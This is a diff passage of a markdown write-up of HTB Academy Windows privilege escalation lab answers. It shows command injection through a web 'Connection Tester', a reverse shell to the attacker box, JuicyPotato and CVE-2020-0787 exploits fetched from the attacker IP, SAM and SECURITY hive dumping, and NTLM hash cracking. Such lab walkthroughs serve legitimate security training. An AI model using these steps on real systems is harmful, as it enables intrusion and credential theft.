 ![Figure 109.3 — Lab execution and output verification (Page 109)](/assets/images/posts/htb-academy/windows-privilege-escalation/p109_03.png)
-*_Figure 109.3 — Lab execution and output verification (Page 109)_*
+*Figure 109.3 — Lab execution and output verification (Page 109)*
 
 
 > **Lab Question (Page 110)**: Find the password for the ldapadmin account somewhere on the system.
@@ -3004,7 +3162,11 @@ proceed from where we were left from the third question**
 Continuing From the SYSTEM shell obtained in the third question, we will need
 PowerShell, if you initiated PowerShell reverse shell in the first place, very well.
 If you initiated a cmd reverse shell, please enter:
+
+```bash
 powershell
+```
+
 to upgrade the shell from cmd to powershell:
 
 
@@ -3017,7 +3179,7 @@ that's why we need the SYSTEM account, and from that doing the third
 question before the second question), either way this is the search command:
 
 ![Figure 110.1 — Lab execution and output verification (Page 110)](/assets/images/posts/htb-academy/windows-privilege-escalation/p110_01.jpg)
-*_Figure 110.1 — Lab execution and output verification (Page 110)_*
+*Figure 110.1 — Lab execution and output verification (Page 110)*
 
 
 > **Lab Question (Page 111)**: Escalate privileges and submit the contents of the flag.txt file on the Administrator Desktop.
@@ -3029,27 +3191,27 @@ question before the second question), either way this is the search command:
 
 Continuing from this 'Connection Tester' we obtained at the end of
 the first question, we will attempt to first gain normal reverse shell:
-lets see if we can use this 'Connection Tester' to run a powershell command,
-lets try:
+let's see if we can use this 'Connection Tester' to run a powershell command,
+let's try:
 127.0.0.1 -n 1 && powershell pwd
 
 
 Ok we have our path 'C:\windows\system32\inetsrv' – we can run powershell
 scripts.
-Lets initiate a reverse shell – we will go revshell and generate windows
+Let's initiate a reverse shell – we will go revshell and generate windows
 ```bash
 powershell #3 base64 payload – targeting our attacker pwnbox machine IP , and
 ```
 port 4444:
 
 ![Figure 111.1 — Lab execution and output verification (Page 111)](/assets/images/posts/htb-academy/windows-privilege-escalation/p111_01.jpg)
-*_Figure 111.1 — Lab execution and output verification (Page 111)_*
+*Figure 111.1 — Lab execution and output verification (Page 111)*
 
 ![Figure 111.2 — Lab execution and output verification (Page 111)](/assets/images/posts/htb-academy/windows-privilege-escalation/p111_02.jpg)
-*_Figure 111.2 — Lab execution and output verification (Page 111)_*
+*Figure 111.2 — Lab execution and output verification (Page 111)*
 
 
-Lets initiate reverse shell listener:
+Let's initiate reverse shell listener:
 ```bash
 nc -lnvp 4444
 ```
@@ -3064,26 +3226,26 @@ But we will get a shell (powershell), let's check our user again:
 Ok it is the ordinary user, time to elevate the privileges.
 
 ![Figure 112.1 — Lab execution and output verification (Page 112)](/assets/images/posts/htb-academy/windows-privilege-escalation/p112_01.jpg)
-*_Figure 112.1 — Lab execution and output verification (Page 112)_*
+*Figure 112.1 — Lab execution and output verification (Page 112)*
 
 ![Figure 112.2 — Lab execution and output verification (Page 112)](/assets/images/posts/htb-academy/windows-privilege-escalation/p112_02.png)
-*_Figure 112.2 — Lab execution and output verification (Page 112)_*
+*Figure 112.2 — Lab execution and output verification (Page 112)*
 
 ![Figure 112.3 — Lab execution and output verification (Page 112)](/assets/images/posts/htb-academy/windows-privilege-escalation/p112_03.jpg)
-*_Figure 112.3 — Lab execution and output verification (Page 112)_*
+*Figure 112.3 — Lab execution and output verification (Page 112)*
 
 ![Figure 112.4 — Lab execution and output verification (Page 112)](/assets/images/posts/htb-academy/windows-privilege-escalation/p112_04.jpg)
-*_Figure 112.4 — Lab execution and output verification (Page 112)_*
+*Figure 112.4 — Lab execution and output verification (Page 112)*
 
 ![Figure 112.5 — Lab execution and output verification (Page 112)](/assets/images/posts/htb-academy/windows-privilege-escalation/p112_05.jpg)
-*_Figure 112.5 — Lab execution and output verification (Page 112)_*
+*Figure 112.5 — Lab execution and output verification (Page 112)*
 
 
-Lets run:
+Let's run:
 ```bash
 whoami /priv
 ```
-to check our privielges:
+to check our privileges:
 
 We have 'SeImpersonatePrivilege', and its enabled. We encountered that
 before in 'SeImpersonate and SeAssignPrimaryToken' section.
@@ -3093,18 +3255,22 @@ mentioned in the section – 'JuicyPotato', we will also need 'nc64.exe' (same a
 the nc.exe used in the last time), this time it is not provided for us in the target
 machine, we will have to bring it with us from the attacking pwnbox.
 
-Before we download the bring the tools to the target machine lets make a
+Before we download the bring the tools to the target machine let's make a
 'C:\Tools' in the target machine, and cd our way there:
+
+```bash
 mkdir C:\Tools
+```
+
 ```bash
 cd C:\Tools
 ```
 
 ![Figure 113.1 — Lab execution and output verification (Page 113)](/assets/images/posts/htb-academy/windows-privilege-escalation/p113_01.jpg)
-*_Figure 113.1 — Lab execution and output verification (Page 113)_*
+*Figure 113.1 — Lab execution and output verification (Page 113)*
 
 ![Figure 113.2 — Lab execution and output verification (Page 113)](/assets/images/posts/htb-academy/windows-privilege-escalation/p113_02.jpg)
-*_Figure 113.2 — Lab execution and output verification (Page 113)_*
+*Figure 113.2 — Lab execution and output verification (Page 113)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -3115,15 +3281,17 @@ c:\windows\system32\cmd.exe -a "/c c:\Tools\nc.exe
 82B4-C3F7A27BA381}"
 
 ![Figure 114.1 — Lab execution and output verification (Page 114)](/assets/images/posts/htb-academy/windows-privilege-escalation/p114_01.jpg)
-*_Figure 114.1 — Lab execution and output verification (Page 114)_*
+*Figure 114.1 — Lab execution and output verification (Page 114)*
 
 ![Figure 114.2 — Lab execution and output verification (Page 114)](/assets/images/posts/htb-academy/windows-privilege-escalation/p114_02.jpg)
-*_Figure 114.2 — Lab execution and output verification (Page 114)_*
+*Figure 114.2 — Lab execution and output verification (Page 114)*
 
 
 #### Technical Methodology & Exploit Execution:
 
+```powershell
 type C:\Users\Administrator\Desktop\flag.txt
+```
 
 
 Alternatively, we can initiate SYSTEM POWERSHELL reverse shell with the
@@ -3134,16 +3302,16 @@ c:\windows\system32\WindowsPowerShell\v1.0\powershell.exe -a
 * -c "{7A6D9C0A-1E7A-41B6-82B4-C3F7A27BA381}"
 
 ![Figure 115.1 — Lab execution and output verification (Page 115)](/assets/images/posts/htb-academy/windows-privilege-escalation/p115_01.jpg)
-*_Figure 115.1 — Lab execution and output verification (Page 115)_*
+*Figure 115.1 — Lab execution and output verification (Page 115)*
 
 ![Figure 115.2 — Lab execution and output verification (Page 115)](/assets/images/posts/htb-academy/windows-privilege-escalation/p115_02.jpg)
-*_Figure 115.2 — Lab execution and output verification (Page 115)_*
+*Figure 115.2 — Lab execution and output verification (Page 115)*
 
 ![Figure 115.3 — Lab execution and output verification (Page 115)](/assets/images/posts/htb-academy/windows-privilege-escalation/p115_03.jpg)
-*_Figure 115.3 — Lab execution and output verification (Page 115)_*
+*Figure 115.3 — Lab execution and output verification (Page 115)*
 
 ![Figure 115.4 — Lab execution and output verification (Page 115)](/assets/images/posts/htb-academy/windows-privilege-escalation/p115_04.jpg)
-*_Figure 115.4 — Lab execution and output verification (Page 115)_*
+*Figure 115.4 — Lab execution and output verification (Page 115)*
 
 
 Now our shell is powershell, we confirm with 'whomi' that we are 'SYSTEM',
@@ -3171,10 +3339,10 @@ them works. So in theory as long the column 'user' is SYSTEM, the CLSID should
 work*
 
 ![Figure 116.1 — Lab execution and output verification (Page 116)](/assets/images/posts/htb-academy/windows-privilege-escalation/p116_01.jpg)
-*_Figure 116.1 — Lab execution and output verification (Page 116)_*
+*Figure 116.1 — Lab execution and output verification (Page 116)*
 
 ![Figure 116.2 — Lab execution and output verification (Page 116)](/assets/images/posts/htb-academy/windows-privilege-escalation/p116_02.png)
-*_Figure 116.2 — Lab execution and output verification (Page 116)_*
+*Figure 116.2 — Lab execution and output verification (Page 116)*
 
 
 > **Lab Question (Page 117)**: After escalating privileges, locate a file named confidential.txt. Submit the contents of this file.
@@ -3185,14 +3353,15 @@ work*
 #### Technical Methodology & Exploit Execution:
 
 on the SYSTEM reverse PowerShell – we run the search command:
-Get-ChildItem -Path C:\ -Filter "confidential.txt" -Recurse
--Force -ErrorAction SilentlyContinue | Select-Object -
-ExpandProperty FullName
+
+```powershell
+Get-ChildItem -Path C:\ -Filter "confidential.txt" -Recurse -Force -ErrorAction SilentlyContinue | Select-Object -ExpandProperty FullName
+```
 In the output there will be several results, in the music folder, but all of them
 are effectively the same file – that is because windows considers them as
 symbolic links of each other:
 
-Lets cat randomly one of the files (doesn't matter which one) – as they are the
+Let's cat randomly one of the files (doesn't matter which one) – as they are the
 same file and will all give the same content:
 ```bash
 cat C:\Users\Administrator\Music\confidential.txt
@@ -3202,18 +3371,18 @@ cat C:\Users\Administrator\Music\confidential.txt
 *Do remember that if the path you take contains spaces, you need to wrap it
 with quotation marks. *
 
-**further explaination about the multiple results for the same file:
+**further explanation about the multiple results for the same file:
 
 **
 
 ![Figure 117.1 — Lab execution and output verification (Page 117)](/assets/images/posts/htb-academy/windows-privilege-escalation/p117_01.jpg)
-*_Figure 117.1 — Lab execution and output verification (Page 117)_*
+*Figure 117.1 — Lab execution and output verification (Page 117)*
 
 ![Figure 117.2 — Lab execution and output verification (Page 117)](/assets/images/posts/htb-academy/windows-privilege-escalation/p117_02.jpg)
-*_Figure 117.2 — Lab execution and output verification (Page 117)_*
+*Figure 117.2 — Lab execution and output verification (Page 117)*
 
 ![Figure 117.3 — Lab execution and output verification (Page 117)](/assets/images/posts/htb-academy/windows-privilege-escalation/p117_03.png)
-*_Figure 117.3 — Lab execution and output verification (Page 117)_*
+*Figure 117.3 — Lab execution and output verification (Page 117)*
 
 
 ### Capstone: Skills Assessment
@@ -3227,29 +3396,31 @@ with quotation marks. *
 
 First, we will RDP login to the target machine with the provided 'htb-
 student' credentials.
-Lets start by searching the machine for any file which contains the word
+Let's start by searching the machine for any file which contains the word
 'iamtheadministrator' in it. We will use the command:
-Get-ChildItem -Path C:\ -Recurse -ErrorAction
-SilentlyContinue -Force | Select-String -Pattern
-"iamtheadministrator" -ErrorAction SilentlyContinue |
+
+```powershell
+Get-ChildItem -Path C:\ -Recurse -ErrorAction SilentlyContinue -Force | Select-String -Pattern "iamtheadministrator" -ErrorAction SilentlyContinue |
+
 Select-Object -ExpandProperty Path -Unique
+```
 The command will display all full path of the files in which the word
 'iamtheadministrator' appears at least once in its content:
 
 The first result is the powershell commands history (which of course will be
 there as we enter the keyword in the command itself) – ignore it.
 The result that we are looking for is 'C:\Windows\Panther\unattend.xml'
-Lets
+Let's
 ```bash
 cat C:\Windows\Panther\unattend.xml
 ```
 and see what we have:
 
 ![Figure 118.1 — Lab execution and output verification (Page 118)](/assets/images/posts/htb-academy/windows-privilege-escalation/p118_01.jpg)
-*_Figure 118.1 — Lab execution and output verification (Page 118)_*
+*Figure 118.1 — Lab execution and output verification (Page 118)*
 
 ![Figure 118.2 — Lab execution and output verification (Page 118)](/assets/images/posts/htb-academy/windows-privilege-escalation/p118_02.jpg)
-*_Figure 118.2 — Lab execution and output verification (Page 118)_*
+*Figure 118.2 — Lab execution and output verification (Page 118)*
 
 
 > **Lab Question (Page 119)**: Escalate privileges to SYSTEM and submit the contents of the flag.txt file on the Administrator Desktop
@@ -3259,15 +3430,15 @@ and see what we have:
 
 #### Technical Methodology & Exploit Execution:
 
-first lets check our build version with the command:
+first let's check our build version with the command:
 [environment]::OSVersion.Version
 The build is 18363:
 
 ![Figure 119.1 — Lab execution and output verification (Page 119)](/assets/images/posts/htb-academy/windows-privilege-escalation/p119_01.jpg)
-*_Figure 119.1 — Lab execution and output verification (Page 119)_*
+*Figure 119.1 — Lab execution and output verification (Page 119)*
 
 ![Figure 119.2 — Lab execution and output verification (Page 119)](/assets/images/posts/htb-academy/windows-privilege-escalation/p119_02.jpg)
-*_Figure 119.2 — Lab execution and output verification (Page 119)_*
+*Figure 119.2 — Lab execution and output verification (Page 119)*
 
 
 It is more advanced than what we had in prior sections, so whatever worked
@@ -3277,7 +3448,7 @@ I've checked some CVE's that might be applicable for built 18363, also known
 as Windows 10 – sub-version 1909.
 The CVE we will be using is CVE-2020-0787 – it based on Windows Background
 Intelligent Transfer Service (BITS) improperly handles symbolic links.
-its exploit can be downloaded from here, lets download it to the target
+its exploit can be downloaded from here, let's download it to the target
 machine:
 
 And save it in our user's home directory, and confirm download to the pwnbox
@@ -3286,23 +3457,27 @@ attacking machine:
 Time to get the executable to the target's machine:
 Before we initiate a server, we will create 'C:\Tools' on the target machine, and
 open powershell there (we do not have built in tools in this target machine):
+
+```bash
 mkdir C:\Tools
+```
+
 ```bash
 cd C:\Tools
 ```
 
 
-when we created 'C:\Tools', and established our powershell there – lets get the
+when we created 'C:\Tools', and established our powershell there – let's get the
 executable:
 
 ![Figure 120.1 — Lab execution and output verification (Page 120)](/assets/images/posts/htb-academy/windows-privilege-escalation/p120_01.jpg)
-*_Figure 120.1 — Lab execution and output verification (Page 120)_*
+*Figure 120.1 — Lab execution and output verification (Page 120)*
 
 ![Figure 120.2 — Lab execution and output verification (Page 120)](/assets/images/posts/htb-academy/windows-privilege-escalation/p120_02.jpg)
-*_Figure 120.2 — Lab execution and output verification (Page 120)_*
+*Figure 120.2 — Lab execution and output verification (Page 120)*
 
 ![Figure 120.3 — Lab execution and output verification (Page 120)](/assets/images/posts/htb-academy/windows-privilege-escalation/p120_03.jpg)
-*_Figure 120.3 — Lab execution and output verification (Page 120)_*
+*Figure 120.3 — Lab execution and output verification (Page 120)*
 
 
 ```bash
@@ -3311,8 +3486,7 @@ python -m http.server 8080
 
 ```bash
 iwr -uri
-http://10.10.15.241:8080/BitsArbitraryFileMoveExploit.exe -
-outfile BitsArbitraryFileMoveExploit.exe
+http://10.10.15.241:8080/BitsArbitraryFileMoveExploit.exe -outfile BitsArbitraryFileMoveExploit.exe
 ```
 
 confirm download on target's machine:
@@ -3322,23 +3496,26 @@ And we run the exploit:
 .\BitsArbitraryFileMoveExploit.exe
 
 
-When exploited – and system cmd will be launched, lets run 'whoami' to
+When exploited – and system cmd will be launched, let's run 'whoami' to
 confirm:
 
-We are system. Lets get the flag from the Administrator's Desktop:
+We are system. Let's get the flag from the Administrator's Desktop:
+
+```powershell
 type C:\Users\Administrator\Desktop\flag.txt
+```
 
 ![Figure 121.1 — Lab execution and output verification (Page 121)](/assets/images/posts/htb-academy/windows-privilege-escalation/p121_01.jpg)
-*_Figure 121.1 — Lab execution and output verification (Page 121)_*
+*Figure 121.1 — Lab execution and output verification (Page 121)*
 
 ![Figure 121.2 — Lab execution and output verification (Page 121)](/assets/images/posts/htb-academy/windows-privilege-escalation/p121_02.jpg)
-*_Figure 121.2 — Lab execution and output verification (Page 121)_*
+*Figure 121.2 — Lab execution and output verification (Page 121)*
 
 ![Figure 121.3 — Lab execution and output verification (Page 121)](/assets/images/posts/htb-academy/windows-privilege-escalation/p121_03.jpg)
-*_Figure 121.3 — Lab execution and output verification (Page 121)_*
+*Figure 121.3 — Lab execution and output verification (Page 121)*
 
 ![Figure 121.4 — Lab execution and output verification (Page 121)](/assets/images/posts/htb-academy/windows-privilege-escalation/p121_04.jpg)
-*_Figure 121.4 — Lab execution and output verification (Page 121)_*
+*Figure 121.4 — Lab execution and output verification (Page 121)*
 
 
 > **Lab Question (Page 122)**: There is 1 disabled local admin user on this system with a weak password that may be used to access other systems in the network and is worth reporting to the client. After escalating privileges retrieve the NTLM hash for this user and crack it offline. Submit the cleartext password for this account.
@@ -3348,11 +3525,15 @@ type C:\Users\Administrator\Desktop\flag.txt
 
 #### Technical Methodology & Exploit Execution:
 
-first lets upgrade our SYSTEM cmd to powershell (by entering
+first let's upgrade our SYSTEM cmd to powershell (by entering
 'powershell':
 
 Then we run:
+
+```powershell
 Get-LocalUser
+```
+
 To get the list of users on the machine, including their 'Enabled' status:
 
 
@@ -3364,13 +3545,13 @@ to get users who belong to the localgroup 'Administrator' and therefore they
 are local admins:
 
 ![Figure 122.1 — Lab execution and output verification (Page 122)](/assets/images/posts/htb-academy/windows-privilege-escalation/p122_01.jpg)
-*_Figure 122.1 — Lab execution and output verification (Page 122)_*
+*Figure 122.1 — Lab execution and output verification (Page 122)*
 
 ![Figure 122.2 — Lab execution and output verification (Page 122)](/assets/images/posts/htb-academy/windows-privilege-escalation/p122_02.jpg)
-*_Figure 122.2 — Lab execution and output verification (Page 122)_*
+*Figure 122.2 — Lab execution and output verification (Page 122)*
 
 ![Figure 122.3 — Lab execution and output verification (Page 122)](/assets/images/posts/htb-academy/windows-privilege-escalation/p122_03.jpg)
-*_Figure 122.3 — Lab execution and output verification (Page 122)_*
+*Figure 122.3 — Lab execution and output verification (Page 122)*
 
 
 The only disabled user who is a local admin is 'aksadmin' – that is our target.
@@ -3386,9 +3567,12 @@ system, and we will get the error:
 *or similar errors to this. *
 We need to find another way to extract those files from
 'C:\Windows\system32\config' – we will get them from the registry:
+
+```powershell
 reg save HKLM\SAM C:\Tools\SAM
 reg save HKLM\SECURITY C:\Tools\SECURITY
 reg save HKLM\SYSEM C:\Tools\SYSTEM
+```
 
 however when attempting to run the commands from the SYSTEM shell:
 
@@ -3400,13 +3584,13 @@ net localgroup administrators htb-student /add
 ```
 
 ![Figure 123.1 — Lab execution and output verification (Page 123)](/assets/images/posts/htb-academy/windows-privilege-escalation/p123_01.jpg)
-*_Figure 123.1 — Lab execution and output verification (Page 123)_*
+*Figure 123.1 — Lab execution and output verification (Page 123)*
 
 ![Figure 123.2 — Lab execution and output verification (Page 123)](/assets/images/posts/htb-academy/windows-privilege-escalation/p123_02.jpg)
-*_Figure 123.2 — Lab execution and output verification (Page 123)_*
+*Figure 123.2 — Lab execution and output verification (Page 123)*
 
 ![Figure 123.3 — Lab execution and output verification (Page 123)](/assets/images/posts/htb-academy/windows-privilege-escalation/p123_03.jpg)
-*_Figure 123.3 — Lab execution and output verification (Page 123)_*
+*Figure 123.3 — Lab execution and output verification (Page 123)*
 
 
 Ok now when we run
@@ -3421,23 +3605,26 @@ shutdown /l
 and after the restart and re-login to our user - we can open powershell on
 administrator:
 
-Now, lets try to rerun the commands:
+Now, let's try to rerun the commands:
+
+```powershell
 reg save HKLM\SAM C:\Tools\SAM
 reg save HKLM\SECURITY C:\Tools\SECURITY
 reg save HKLM\SYSTEM C:\Tools\SYSTEM
+```
 
 ![Figure 124.1 — Lab execution and output verification (Page 124)](/assets/images/posts/htb-academy/windows-privilege-escalation/p124_01.jpg)
-*_Figure 124.1 — Lab execution and output verification (Page 124)_*
+*Figure 124.1 — Lab execution and output verification (Page 124)*
 
 ![Figure 124.2 — Lab execution and output verification (Page 124)](/assets/images/posts/htb-academy/windows-privilege-escalation/p124_02.jpg)
-*_Figure 124.2 — Lab execution and output verification (Page 124)_*
+*Figure 124.2 — Lab execution and output verification (Page 124)*
 
 ![Figure 124.3 — Lab execution and output verification (Page 124)](/assets/images/posts/htb-academy/windows-privilege-escalation/p124_03.jpg)
-*_Figure 124.3 — Lab execution and output verification (Page 124)_*
+*Figure 124.3 — Lab execution and output verification (Page 124)*
 
 
 ![Figure 125.1 — Lab execution and output verification (Page 125)](/assets/images/posts/htb-academy/windows-privilege-escalation/p125_01.jpg)
-*_Figure 125.1 — Lab execution and output verification (Page 125)_*
+*Figure 125.1 — Lab execution and output verification (Page 125)*
 
 
 ```bash
@@ -3446,29 +3633,37 @@ python server.py
 and for upload, on the target machine we run the powershell upload script 3
 times replacing the `<target-file>` with SAM,SYSTEM,SECURITY .
 
-Lets confirm upload to the attacking pwnbox for offline cracking:
+Let's confirm upload to the attacking pwnbox for offline cracking:
 
-Ok all the necessary files are in the pwnbox – lets extract the login dump with
+Ok all the necessary files are in the pwnbox – let's extract the login dump with
 'secretsdump' tool:
+
+```bash
 secretsdump.py -system SYSTEM -security SECURITY -sam SAM
+```
+
 local
 
 
 And we got the login dump, including our target user – 'wksadmin' NTLM hash
-Lets enter the hash to 'hash.txt' file:
+Let's enter the hash to 'hash.txt' file:
+
+```bash
 touch hash.txt
+```
+
 ```bash
 echo 5835048ce94ad0564e29a924a03510ef > hash.txt
 ```
 
 ![Figure 126.1 — Lab execution and output verification (Page 126)](/assets/images/posts/htb-academy/windows-privilege-escalation/p126_01.jpg)
-*_Figure 126.1 — Lab execution and output verification (Page 126)_*
+*Figure 126.1 — Lab execution and output verification (Page 126)*
 
 ![Figure 126.2 — Lab execution and output verification (Page 126)](/assets/images/posts/htb-academy/windows-privilege-escalation/p126_02.jpg)
-*_Figure 126.2 — Lab execution and output verification (Page 126)_*
+*Figure 126.2 — Lab execution and output verification (Page 126)*
 
 ![Figure 126.3 — Lab execution and output verification (Page 126)](/assets/images/posts/htb-academy/windows-privilege-escalation/p126_03.png)
-*_Figure 126.3 — Lab execution and output verification (Page 126)_*
+*Figure 126.3 — Lab execution and output verification (Page 126)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -3484,13 +3679,13 @@ hashcat -m 1000 hash.txt rockyou.txt
 We got the password!
 
 ![Figure 127.1 — Lab execution and output verification (Page 127)](/assets/images/posts/htb-academy/windows-privilege-escalation/p127_01.jpg)
-*_Figure 127.1 — Lab execution and output verification (Page 127)_*
+*Figure 127.1 — Lab execution and output verification (Page 127)*
 
 ![Figure 127.2 — Lab execution and output verification (Page 127)](/assets/images/posts/htb-academy/windows-privilege-escalation/p127_02.jpg)
-*_Figure 127.2 — Lab execution and output verification (Page 127)_*
+*Figure 127.2 — Lab execution and output verification (Page 127)*
 
 ![Figure 127.3 — Lab execution and output verification (Page 127)](/assets/images/posts/htb-academy/windows-privilege-escalation/p127_03.jpg)
-*_Figure 127.3 — Lab execution and output verification (Page 127)_*
+*Figure 127.3 — Lab execution and output verification (Page 127)*
 
 
 ---
